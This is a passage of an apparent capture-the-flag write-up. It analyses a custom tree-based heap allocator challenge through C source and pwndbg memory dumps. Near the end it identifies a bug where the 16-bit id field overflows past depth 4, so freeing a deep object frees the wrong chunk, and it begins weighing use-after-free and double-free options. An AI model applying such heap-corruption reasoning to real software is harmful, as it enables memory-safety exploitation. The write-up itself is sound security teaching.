+    parent->slots[idx] = TAG_PTR(p, TBP_NODE | TBP_EMPTY);
+    p->body_inuse = 1;
+    p->depth = parent->depth + 1;
+  }
+
+  p->magic = NODE_MAGIC;
+  p->slots = slots;
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_obj_t *victim = (tbp_obj_t *)(mem + size*i);
+    p->slots[i] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+    victim->size = size;
+    victim->depth = p->depth + 1;
+    victim->id = id | (i << 4 * p->depth);
+    victim->magic = OBJ_MAGIC;
+  }
+  return p;
+}
+```
+
+In `__alloc_node`, we see that the node initialization logic for new trees and
+that of existing trees differ slightly. For new trees, since `parent` is NULL,
+we need to allocate a small block of memory to store the tree metadata. For
+existing trees, we store the metadata inline with the chunk itself. We shall
+take another look at this later. First, this is the definition of `tbp_node_t`:
+
+```c title="tree.c" showLineNumbers startLineNumber=58
+typedef struct node {
+  tbp_tagged *slots;
+  uint32_t depth;
+  uint16_t magic;
+  // 3 body problem mentioned
+  uint8_t body_inuse;
+} tbp_node_t;
+```
+
+As you can see, `tbp_node_t` is pretty compact - it only uses 0x0f bytes! This
+struct will be allocated for the root of the tree.
+
+Let's see what happens after allocating memory for a new node.
+
+```c title="tree.c" showLineNumbers startLineNumber=73 collapse={5-19, 25-31}
+// id is the id of the node to allocate
+// if parent is set, will use the parent's child to serve the node
+// else, this is a new tree and we should allocate afresh
+tbp_node_t *__alloc_node(size_t size, uint16_t id, tbp_node_t *parent) {
+  uint16_t slot_capacity = MAX_TREE_SLOTS;
+  tbp_node_t *p;
+  size_t idx = 0;
+
+  if (parent) {
+    idx = id >> 4 * parent->depth;
+  }
+
+  if (parent) {
+    p = UNTAG_PTR(parent->slots[idx], tbp_node_t);
+  } else {
+    p = calloc(sizeof(tbp_node_t), 1);
+    if (!p) printerr("__alloc_node(): failed to alloc tree");
+  }
+
+  tbp_tagged *slots = calloc(sizeof(tbp_tagged), slot_capacity);
+  if (!slots) printerr("__alloc_node(): failed to alloc slots");
+
+  char *mem = calloc(size, slot_capacity);
+  if (!mem) printerr("__alloc_node(): failed to alloc slots");
+
+  if (parent) {
+    parent->slots[idx] = TAG_PTR(p, TBP_NODE | TBP_EMPTY);
+    p->body_inuse = 1;
+    p->depth = parent->depth + 1;
+  }
+
+  p->magic = NODE_MAGIC;
+  p->slots = slots;
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_obj_t *victim = (tbp_obj_t *)(mem + size*i);
+    p->slots[i] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+    victim->size = size;
+    victim->depth = p->depth + 1;
+    victim->id = id | (i << 4 * p->depth);
+    victim->magic = OBJ_MAGIC;
+  }
+  return p;
+}
+```
+
+After the node is allocated, 2 regions of memory are allocated - the slots
+region and the mem region. The slots region stores `MAX_TREE_SLOTS` number of
+pointers to the mem region (`MAX_TREE_SLOTS` being 0x10). The mem region is
+allocated such that there is enough space to store `MAX_TREE_SLOTS` objects of
+size `size`. Then, the slots array is initialized by dividing the mem region
+into 0x10 slices of `size`, and setting some metadata for each slice in the mem
+region.
+
+Here's how the slots region looks like after allocating 4 objects:
+
+```ansi title="slots"
+[22;1;32mpwndbg> [22;39mx/16gx 0x555555d5c030
+[34m0x555555d5c030[39m:	0x0000555555d5c0c5	0x0000555555d5c0e5
+[34m0x555555d5c040[39m:	0x0000555555d5c105	0x0000555555d5c125
+[34m0x555555d5c050[39m:	0x0000555555d5c146	0x0000555555d5c166
+[34m0x555555d5c060[39m:	0x0000555555d5c186	0x0000555555d5c1a6
+[34m0x555555d5c070[39m:	0x0000555555d5c1c6	0x0000555555d5c1e6
+[34m0x555555d5c080[39m:	0x0000555555d5c206	0x0000555555d5c226
+[34m0x555555d5c090[39m:	0x0000555555d5c246	0x0000555555d5c266
+[34m0x555555d5c0a0[39m:	0x0000555555d5c286	0x0000555555d5c2a6[m
+```
+
+As can be seen, the first 4 slots are tagged as 0x5, while the rest are tagged
+as 0x6. We'll inspect the tagging mechanism more closely later, but here we can
+already infer that 0x5 is used to mark an allocated slot, while 0x6 is used to
+mark a free slot.
+
+Each slot in the slots array is pointing to a 0x20 slice of memory in the mem
+region. Since we already have a way to point to free and allocated regions of
+memory, we don't need to store a freelist anymore!
+
+Here's what the mem region looks like:
+
+```ansi title="mem"
+[22;1;32mpwndbg> [22;39mx/32gx 0x0000555555d5c0c0
+[34m0x555555d5c0c0[39m:	0x00000000dead0020	0x0000000000000001
+[34m0x555555d5c0d0[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c0e0[39m:	0x00000001dead0020	0x0000000000000001
+[34m0x555555d5c0f0[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c100[39m:	0x00000002dead0020	0x0000000000000001
+[34m0x555555d5c110[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c120[39m:	0x00000003dead0020	0x0000000000000001
+[34m0x555555d5c130[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c140[39m:	0x00000004dead0020	0x0000000000000001
+[34m0x555555d5c150[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c160[39m:	0x00000005dead0020	0x0000000000000001
+[34m0x555555d5c170[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c180[39m:	0x00000006dead0020	0x0000000000000001
+[34m0x555555d5c190[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c1a0[39m:	0x00000007dead0020	0x0000000000000001
+[34m0x555555d5c1b0[39m:	0x0000000000000000	0x0000000000000000[m
+```
+
+Each slice of memory (let's call them objects from now on) has 0x10 bytes of
+metadata before the actual data of the chunk, just like in regular `ptmalloc`.
+
+Below is the definition of `tbp_obj_t`:
+
+```c title="tree.c" showLineNumbers startLineNumber=51
+typedef struct obj {
+  uint16_t size;
+  uint16_t magic;
+  uint16_t id;
+  uint32_t depth;
+} tbp_obj_t;
+```
+
+So, the first 0x8 bytes stores 3 fields - size (0x20), magic (0xdead), and id
+(some 16-bit integer ranging from 0x0 to 0x7 in the example above). The next 0x8
+bytes stores the depth of the object, which is presumably the number of hops
+needed to reach the object from the root node.
+
+---
+
+Earlier in `__alloc_node`, we also saw that there was a slightly interesting
+behaviour for non-root nodes that have a parent. Let's attempt to trigger this
+behaviour by allocating 0x11 objects.
+
+```ansi title="slots"
+[22;1;32mpwndbg> [22;39mx/16gx 0x555555d5c030
+[34m0x555555d5c030[39m:	0x0000555555d5c0ca	0x0000555555d5c0e5
+[34m0x555555d5c040[39m:	0x0000555555d5c105	0x0000555555d5c125
+[34m0x555555d5c050[39m:	0x0000555555d5c145	0x0000555555d5c165
+[34m0x555555d5c060[39m:	0x0000555555d5c185	0x0000555555d5c1a5
+[34m0x555555d5c070[39m:	0x0000555555d5c1c5	0x0000555555d5c1e5
+[34m0x555555d5c080[39m:	0x0000555555d5c205	0x0000555555d5c225
+[34m0x555555d5c090[39m:	0x0000555555d5c245	0x0000555555d5c265
+[34m0x555555d5c0a0[39m:	0x0000555555d5c285	0x0000555555d5c2a5[m
+```
+
+As can be seen, the first slot gets tagged as 0xa instead of 0x5. So, we can
+infer that nodes are marked as 0xa. Let's see also what the object will be
+converted to.
+
+```ansi title="mem"
+[22;1;32mpwndbg> [22;39mx/32gx 0x555555d5c0c0
+[34m0x555555d5c0c0[39m:	0x0000555555d5c2d0	0x0001beef00000001
+[34m0x555555d5c0d0[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c0e0[39m:	0x00000001dead0020	0x0000000000000001
+[34m0x555555d5c0f0[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c100[39m:	0x00000002dead0020	0x0000000000000001
+[34m0x555555d5c110[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c120[39m:	0x00000003dead0020	0x0000000000000001
+[34m0x555555d5c130[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c140[39m:	0x00000004dead0020	0x0000000000000001
+[34m0x555555d5c150[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c160[39m:	0x00000005dead0020	0x0000000000000001
+[34m0x555555d5c170[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c180[39m:	0x00000006dead0020	0x0000000000000001
+[34m0x555555d5c190[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c1a0[39m:	0x00000007dead0020	0x0000000000000001
+[34m0x555555d5c1b0[39m:	0x0000000a66647361	0x0000000000000000[m
+```
+
+As expected, `tbp_node_t` overlays the metadata for `tbp_obj_t`, now storing
+the slots pointer in the first 0x8 bytes, depth in the next 0x4 bytes, magic in
+the next 0x2 bytes, and the `body_in_use` boolean in the next byte. From
+`body_in_use`, we can infer that a node can still store 1 element, since the
+data from the previously allocated chunk is still there at 0x555555d5c0d0.
+
+Below is the slots of the child node:
+
+```ansi title="slots"
+[22;1;32mpwndbg> [22;39mx/16gx 0x0000555555d5c2d0
+[34m0x555555d5c2d0[39m:	0x0000555555d5c365	0x0000555555d5c386
+[34m0x555555d5c2e0[39m:	0x0000555555d5c3a6	0x0000555555d5c3c6
+[34m0x555555d5c2f0[39m:	0x0000555555d5c3e6	0x0000555555d5c406
+[34m0x555555d5c300[39m:	0x0000555555d5c426	0x0000555555d5c446
+[34m0x555555d5c310[39m:	0x0000555555d5c466	0x0000555555d5c486
+[34m0x555555d5c320[39m:	0x0000555555d5c4a6	0x0000555555d5c4c6
+[34m0x555555d5c330[39m:	0x0000555555d5c4e6	0x0000555555d5c506
+[34m0x555555d5c340[39m:	0x0000555555d5c526	0x0000555555d5c546[m
+```
+
+And its mem:
+
+```ansi title="mem"
+[22;1;32mpwndbg> [22;39mx/32gx 0x0000555555d5c360
+[34m0x555555d5c360[39m:	0x00000000dead0020	0x0000000000000002
+[34m0x555555d5c370[39m:	0x0000000a66647361	0x0000000000000000
+[34m0x555555d5c380[39m:	0x00000010dead0020	0x0000000000000002
+[34m0x555555d5c390[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c3a0[39m:	0x00000020dead0020	0x0000000000000002
+[34m0x555555d5c3b0[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c3c0[39m:	0x00000030dead0020	0x0000000000000002
+[34m0x555555d5c3d0[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c3e0[39m:	0x00000040dead0020	0x0000000000000002
+[34m0x555555d5c3f0[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c400[39m:	0x00000050dead0020	0x0000000000000002
+[34m0x555555d5c410[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c420[39m:	0x00000060dead0020	0x0000000000000002
+[34m0x555555d5c430[39m:	0x0000000000000000	0x0000000000000000
+[34m0x555555d5c440[39m:	0x00000070dead0020	0x0000000000000002
+[34m0x555555d5c450[39m:	0x0000000000000000	0x0000000000000000[m
+```
+
+A few new things to note here. Firstly, the depth has increased from 0x1 to 0x2
+as expected. Secondly, the id field now starts at 0x00 and increases by 0x10
+every time. Seems like the first nibble is used to store the index of the child
+node, while the second nibble is used to store the index of the object itself,
+within the child node's slots.
+
+Interestingly, we also note that nodes no longer keep track of id. It's a rather
+strange design choice of the allocator that nodes do not need to track id while
+objects need to. We'll look more into this design choice later as well.
+
+Lastly, the tagging mechanism is as such:
+
+```c title="tree.c" showLineNumbers startLineNumber=27
+#define TBP_OBJ            0b0100
+#define TBP_NODE           0b1000
+#define TBP_EMPTY          0b0010
+#define TBP_FULL           0b0001
+```
+
+This aligns with what we've seen earlier: a full object (`TBP_OBJ | TBP_FULL`)
+would be tagged as 0b0101, which is 0x5; a partial node (`TBP_NODE | TBP_EMPTY`)
+would be tagged as 0b1010, which is 0xa, and so on.
+
+## A Game of Pool
+
+> Physics has never existed, and will never exist.
+
+Now that we have a rough idea of what's going on under the hood, let's inspect
+the code more carefully. We've already seen the `__alloc_node` function earlier,
+so now let's look at `__alloc_obj`.
+
+```c title="tree.c" showLineNumbers startLineNumber=147
+// id is the id of the node we're allocating from
+void *__alloc_obj(size_t size, uint16_t id, tbp_node_t *node) {
+  // 1. look for free object
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_OBJ | TBP_EMPTY)) {
+      // found free slot, let's return this
+      tbp_obj_t *victim = UNTAG_PTR(victim_tagged, tbp_obj_t);
+      node->slots[i] = TAG_PTR(victim, TBP_OBJ | TBP_FULL);
+
+      victim->magic = OBJ_MAGIC;
+      victim->size = size;
+
+      return OBJ_TO_MEM(victim);
+    }
+  }
+
+  // 2. look for a node with body not inuse
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) & (TBP_NODE)) {
+      tbp_node_t *victim_node = UNTAG_PTR(victim_tagged, tbp_node_t);
+      if (!victim_node->body_inuse) {
+        victim_node->body_inuse = 1;
+        return OBJ_TO_MEM(victim_node);
+      }
+    }
+  }
+
+  // 3. look for partial node
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_NODE | TBP_EMPTY)) {
+      // one of children nodes is partial, use that
+      tbp_node_t *victim_node = UNTAG_PTR(victim_tagged, tbp_node_t);
+      void *victim = __alloc_obj(size, id | (i << 4 * node->depth), victim_node);
+
+      // update victim node flags if full
+      if (is_node_full(victim_node)) {
+        node->slots[i] = TAG_PTR(victim_node, TBP_NODE | TBP_FULL);
+      }
+      return victim;
+    }
+  }
+
+  // 4. all slots are either allocated objs or full nodes
+  //    so look for allocated obj to expand
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_OBJ | TBP_FULL)) {
+      // expand the first full object we find
+      tbp_node_t *new_node = __alloc_node(size, id | (i << 4 * node->depth), node);
+
+      // then return an object from this node
+      return __alloc_obj(size, id | (i << 4 * node->depth), new_node);
+    }
+  }
+
+  // 5. all slots are full nodes
+  //    mark all nodes as partial now,
+  //    we will start expanding sequentially
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_node_t *p = UNTAG_PTR(node->slots[i], tbp_node_t);
+    node->slots[i] = TAG_PTR(p, TBP_NODE | TBP_EMPTY);
+  }
+
+  // after 5, we should be able to pass again
+  return __alloc_obj(size, id, node);
+}
+```
+
+Here, we notice that depending on the state of the allocator, there are 5
+different paths that we can take.
+
+The first path is taken when there exists a slot in the specified node that is a
+free object.
+
+```c title="tree.c" showLineNumbers startLineNumber=149
+  // 1. look for free object
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_OBJ | TBP_EMPTY)) {
+      // found free slot, let's return this
+      tbp_obj_t *victim = UNTAG_PTR(victim_tagged, tbp_obj_t);
+      node->slots[i] = TAG_PTR(victim, TBP_OBJ | TBP_FULL);
+
+      victim->magic = OBJ_MAGIC;
+      victim->size = size;
+
+      return OBJ_TO_MEM(victim);
+    }
+  }
+```
+
+If such a slot exists, then we tag the pointer as a full object, set the magic
+and size accordingly, and return the contents pointer to the caller.
+
+The second path is considered if the specified node has no empty objects. We
+attempt to reuse any nodes who had their body cleared, indicated by the
+`body_inuse` boolean.
+
+```c title="tree.c" showLineNumbers startLineNumber=164
+  // 2. look for a node with body not inuse
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) & (TBP_NODE)) {
+      tbp_node_t *victim_node = UNTAG_PTR(victim_tagged, tbp_node_t);
+      if (!victim_node->body_inuse) {
+        victim_node->body_inuse = 1;
+        return OBJ_TO_MEM(victim_node);
+      }
+    }
+  }
+```
+
+If found, we mark the node as in use, and return the contents pointer to the
+caller.
+
+Next, the third path is considered if there are no easy paths out. Now, we see
+if there are any nodes marked as `TBP_EMPTY`, which is used to indicate a
+partial node. Because of the tree structure, partial node does not only
+refer to a node with children marked as `TBP_OBJ | TBP_EMPTY`, but also
+`TBP_NODE | TBP_EMPTY`. This is necessary so that we can know how to recurse
+down the tree to the target node.
+
+```c title="tree.c" showLineNumbers startLineNumber=176
+  // 3. look for partial node
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_NODE | TBP_EMPTY)) {
+      // one of children nodes is partial, use that
+      tbp_node_t *victim_node = UNTAG_PTR(victim_tagged, tbp_node_t);
+      void *victim = __alloc_obj(size, id | (i << 4 * node->depth), victim_node);
+
+      // update victim node flags if full
+      if (is_node_full(victim_node)) {
+        node->slots[i] = TAG_PTR(victim_node, TBP_NODE | TBP_FULL);
+      }
+      return victim;
+    }
+  }
+```
+
+If such a node is found, then we will recursively call `__alloc_obj` on the
+target node. Note that we shift id here according to the algorithm `id | (i <<
+4 * node->depth)`. Therefore, starting from the least significant nibble, each
+nibble in id will point us to the slot to take so that we can traverse down the
+tree and reach our desired object.
+
+If no partial nodes are found, there might still be full objects that can be
+converted to partial nodes. Let's look for any such full objects.
+
+```c title="tree.c" showLineNumbers startLineNumber=192
+  // 4. all slots are either allocated objs or full nodes
+  //    so look for allocated obj to expand
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_tagged victim_tagged = node->slots[i];
+    if (PTR_TAG(victim_tagged) == (TBP_OBJ | TBP_FULL)) {
+      // expand the first full object we find
+      tbp_node_t *new_node = __alloc_node(size, id | (i << 4 * node->depth), node);
+
+      // then return an object from this node
+      return __alloc_obj(size, id | (i << 4 * node->depth), new_node);
+    }
+  }
+```
+
+If such a full object is found, then we call `__alloc_node` on this object to
+convert it to a partial node. This is the second path that we briefly explored
+in `__alloc_node` earlier. The result, as we saw earlier, is that the metadata
+of the current full object will be converted to metadata of the node.
+
+If no such full object is found, then our victim node must contain all slots
+marked as `TBP_NODE | TBP_FULL`. If this is the case, we need to tell the
+allocator to start converting grandchildren objects to nodes. 
+
+```c title="tree.c" showLineNumbers startLineNumber=205
+  // 5. all slots are full nodes
+  //    mark all nodes as partial now,
+  //    we will start expanding sequentially
+  for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+    tbp_node_t *p = UNTAG_PTR(node->slots[i], tbp_node_t);
+    node->slots[i] = TAG_PTR(p, TBP_NODE | TBP_EMPTY);
+  }
+
+  // after 5, we should be able to pass again
+  return __alloc_obj(size, id, node);
+```
+
+We will mark each child as partial, which will induce the allocator to choose
+the first partial node on the next pass through this victim node. After the
+allocator has chosen this partial node, the state of this node is no business of
+ours. We will trust that the allocator will be able to handle all possible
+states of this partial node.
+
+---
+
+I'm sure a pwn master such as yourself would have spotted the vulnerability at
+this point. However, let's continue analyzing the `tbp_free` function before
+jumping into the vulnerability.
+
+Here is the `tbp_free` function. It's not as complicated as allocation.
+
+```c title="tree.c" showLineNumbers startLineNumber=291
+void tbp_free(void *p) {
+  if (p == NULL) return;
+
+  tbp_obj_t *obj = MEM_TO_OBJ(p);
+
+  if (obj->magic == OBJ_MAGIC) {
+    // is obj
+    // use the id to recurse down the tree
+
+    tbp_obj_t *obj = MEM_TO_OBJ(p);
+    uint32_t size = obj->size;
+
+    tbp_node_t *tree = trees[SIZE_TO_IDX(size)];
+    __free_obj(obj->id, size, tree, 0, obj->depth - 1);
+    return;
+  } else {
+    // is node, clear inuse
+    tbp_node_t *node = MEM_TO_NODE(p);
+    node->body_inuse = 0;
+
+    // you are bugs!
+    memcpy(NODE_TO_MEM(node), "BUGS\x00", 5);
+
+    /* 
+       note: we guarantee there exists no node with all leaves empty AND body_inuse
+       if a node has all leaves empty, it is always converted to an obj
+       therefore, there is no need to check here if the node is empty
+    */
+    return;
+  }
+}
+```
+
+We need to remember that `tbp_free` will be passed a pointer to the contents of
+the chunk that should be freed. This will complicate things for us; we can't
+rely on the tagged pointer mechanism to know whether the supplied memory region
+is a node or object. All we have access to is the metadata of the object or
+node. Therefore, we need to rely on the magic value; we attempt to cast the
+pointer to an object, then check if the magic value is equal to `OBJ_MAGIC`,
+which is 0xdead. If it is, then we proceed with object freeing. If not, node
+freeing is very simple - we just mark `body_inuse` as false and exit.
+
+For object freeing, we need to retrieve the id value of the object. This allows
+us to traverse down the tree to reach our victim object. The reason why we need
+to traverse down using the id is because we must get a pointer to the parent
+node, which we do not have currently.
+
+Below is `__free_obj`, which is used to handle the freeing logic.
+
+```c title="tree.c" showLineNumbers startLineNumber=231 collapse={28-54}
+// this function is to handle traversal of tree to free target obj
+void __free_obj(uint16_t id, size_t size, tbp_node_t *node, size_t path, uint16_t remaining_depth) {
+  uint8_t idx = id & 0xf;
+
+  if (idx >= MAX_TREE_SLOTS) {
+    printerr("__free_obj(): invalid id");
+  }
+  tbp_tagged victim_tagged = node->slots[idx];
+
+  if (remaining_depth == 0) {
+    // reached the object to free
+    // victim will be an object, we already checked in tbp_free earlier
+    tbp_obj_t *victim = UNTAG_PTR(victim_tagged, tbp_obj_t);
+
+    if (victim->magic != OBJ_MAGIC) {
+      printf("warning: unknown magic %p\n", victim->magic);
+    }
+
+    // you are bugs!
+    memcpy(OBJ_TO_MEM(victim), "BUGS\x00", 5);
+
+    // mark obj as free
+    node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+  } else {
+    tbp_node_t *victim = UNTAG_PTR(victim_tagged, tbp_node_t);
+
+    __free_obj(id >> 4, size, victim, path | (idx << 4 * node->depth), remaining_depth - 1);
+
+    // only for children nodes, check if all leaves are free
+    for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+      if (PTR_TAG(victim->slots[i]) != (TBP_OBJ | TBP_EMPTY)) {
+        // mark the victim node as partial
+        node->slots[idx] = TAG_PTR(victim, TBP_NODE | TBP_EMPTY);
+        return;
+      }
+    }
+
+    // if we're here, all leaves in the child node are (TBP_OBJ | TBP_EMPTY)
+    // convert it to an obj
+    free(UNTAG_PTR(victim->slots[0], tbp_obj_t));
+    free(victim->slots);
+    victim->slots = NULL;
+    if (victim->body_inuse) {
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_FULL);
+    } else {
+      // unfortunately, if the parent node was previously marked as full
+      // there is no way for us to access this node
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+    }
+    tbp_obj_t *victim1 = (tbp_obj_t *)victim;
+    victim1->depth = victim->depth;
+    victim1->id = (path << 4) | idx;
+    victim1->size = size;
+    victim1->magic = OBJ_MAGIC;
+  }
+  return;
+}
+```
+
+The first part of the algorithm is quite simple. We convert id to idx, which is
+the index of the slot that we should take to reach the child according to the
+id. Then, if `remaining_depth` is 0, we find that we have reached the target
+object, and mark it as free before returning. If `remaining_depth` is not 0,
+then we use the calculated idx to select the correct victim node and recurse on
+that node, decrementing `remaining_depth` appropriately.
+
+Eventually, we will be able to reach our child. Now, the second part of the
+algorithm will commence. For each node that we've traversed through, we need to
+check if the victim node has all its children marked as `TBP_OBJ | TBP_EMPTY`.
+Such a node will be considered completely empty by the allocator. If this is not
+the case, then we just tag the victim node's slot as `TBP_NODE | TBP_EMPTY` (it
+is definitely a partial node since we just freed an object from it). 
+
+If we find that all children are `TBP_OBJ | TBP_EMPTY`, then this node can be
+converted to an object, regardless of whether body is inuse or not. Note that
+this second part of the algorithm intentionally skips the root of a tree, since
+the root of a tree should never be converted to an object.
+
+```c title="tree.c" showLineNumbers startLineNumber=259
+    // only for children nodes, check if all leaves are free
+    for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+      if (PTR_TAG(victim->slots[i]) != (TBP_OBJ | TBP_EMPTY)) {
+        // mark the victim node as partial
+        node->slots[idx] = TAG_PTR(victim, TBP_NODE | TBP_EMPTY);
+        return;
+      }
+    }
+
+    // if we're here, all leaves in the child node are (TBP_OBJ | TBP_EMPTY)
+    // convert it to an obj
+    free(UNTAG_PTR(victim->slots[0], tbp_obj_t));
+    free(victim->slots);
+    victim->slots = NULL;
+    if (victim->body_inuse) {
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_FULL);
+    } else {
+      // unfortunately, if the parent node was previously marked as full
+      // there is no way for us to access this node
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+    }
+    tbp_obj_t *victim1 = (tbp_obj_t *)victim;
+    victim1->depth = victim->depth;
+    victim1->id = (path << 4) | idx;
+    victim1->size = size;
+    victim1->magic = OBJ_MAGIC;
+```
+
+To convert a node into an object, we need to free the slots array as well as the
+mem region. Then, if the body is still in use, convert this slot to a `TBP_OBJ |
+TBP_FULL`. Otherwise, convert it to a `TBP_OBJ | TBP_EMPTY`. Lastly, set all the
+metadata fields for the newly-converted object.
+
+## Sophon
+
+> "Will you unfold a proton into four dimensions?"
+
+Now that we have understood the fundamental workings of the allocator, we should
+look into the main bug at hand.
+
+The indexing mechanism uses a `uint16_t` field to store each index. Since each
+nibble corresponds to an index, this means that the field can only store up to 4
+indices. However, as we can imagine, our tree can go to depth 5 and above. What
+would happen if we try to index a depth 5 node? (Note that id is only used when
+we're freeing an object.)
+
+Let's first try to spray enough depth 5 objects and see what happens to our id.
+
+```ansi
+[22;1;32mpwndbg> [22;39mx/32gx 0x5555562f5a00
+[34m0x5555562f5a00[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5a10[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5a20[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5a30[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5a40[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5a50[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5a60[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5a70[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5a80[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5a90[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5aa0[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5ab0[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5ac0[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5ad0[39m:	0x0000000000000000	0x0000000000000000
+[34m0x5555562f5ae0[39m:	0x00001111dead0020	0x0000000000000005
+[34m0x5555562f5af0[39m:	0x0000000000000000	0x0000000000000000[m
+```
+
+Here, I intentionally traversed down the 2nd slot of each node to show more
+clearly the id field. As we expected, the id stored for each of the objects is
+0x1111, but in reality it should be 0x01111, 0x11111, 0x21111 and so on. This
+means that when we try to free an object, the id fields of all 16 objects in
+the node are indistinguishable!
+
+Now, let's see how `__free_obj` uses the id field.
+
+```c title="tree.c" showLineNumbers startLineNumber=231 collapse={3-23, 28-37}
+// this function is to handle traversal of tree to free target obj
+void __free_obj(uint16_t id, size_t size, tbp_node_t *node, size_t path, uint16_t remaining_depth) {
+  uint8_t idx = id & 0xf;
+
+  if (idx >= MAX_TREE_SLOTS) {
+    printerr("__free_obj(): invalid id");
+  }
+  tbp_tagged victim_tagged = node->slots[idx];
+
+  if (remaining_depth == 0) {
+    // reached the object to free
+    // victim will be an object, we already checked in tbp_free earlier
+    tbp_obj_t *victim = UNTAG_PTR(victim_tagged, tbp_obj_t);
+
+    if (victim->magic != OBJ_MAGIC) {
+      printf("warning: unknown magic %p\n", victim->magic);
+    }
+
+    // you are bugs!
+    memcpy(OBJ_TO_MEM(victim), "BUGS\x00", 5);
+
+    // mark obj as free
+    node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+  } else {
+    tbp_node_t *victim = UNTAG_PTR(victim_tagged, tbp_node_t);
+
+    __free_obj(id >> 4, size, victim, path | (idx << 4 * node->depth), remaining_depth - 1);
+
+    // only for children nodes, check if all leaves are free
+    for (uint16_t i = 0; i < MAX_TREE_SLOTS; i++) {
+      if (PTR_TAG(victim->slots[i]) != (TBP_OBJ | TBP_EMPTY)) {
+        // mark the victim node as partial
+        node->slots[idx] = TAG_PTR(victim, TBP_NODE | TBP_EMPTY);
+        return;
+      }
+    }
+
+    // if we're here, all leaves in the child node are (TBP_OBJ | TBP_EMPTY)
+    // convert it to an obj
+    free(UNTAG_PTR(victim->slots[0], tbp_obj_t));
+    free(victim->slots);
+    victim->slots = NULL;
+    if (victim->body_inuse) {
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_FULL);
+    } else {
+      // unfortunately, if the parent node was previously marked as full
+      // there is no way for us to access this node
+      node->slots[idx] = TAG_PTR(victim, TBP_OBJ | TBP_EMPTY);
+    }
+    tbp_obj_t *victim1 = (tbp_obj_t *)victim;
+    victim1->depth = victim->depth;
+    victim1->id = (path << 4) | idx;
+    victim1->size = size;
+    victim1->magic = OBJ_MAGIC;
+  }
+  return;
+}
+```
+
+In the `__free_obj` function, the id is shifted right by 4 when calling itself
+recursively. When going from depth 4 to depth 5, id will always be within range
+0x0 - 0xf, so right shifting this value by 4 will give us 0x0 in all cases. This
+means that regardless of which object we intended to free, only the first object
+of a depth 5 node will actually be freed. This means that freeing a given
+chunk will actually cause us to free another chunk.
+
+But what can we really do with this buggy free? 
+
+We might default to trying a UAF or double free. However, because of the way the
+allocator is designed, there is no metadata stored inline in the contents of a
+chunk, so a UAF would not allow us to edit anything important. 
+
+A double free would not corrupt anything either - freeing a chunk twice will
+simply mark the chunk as free again when it was already marked as free before. 
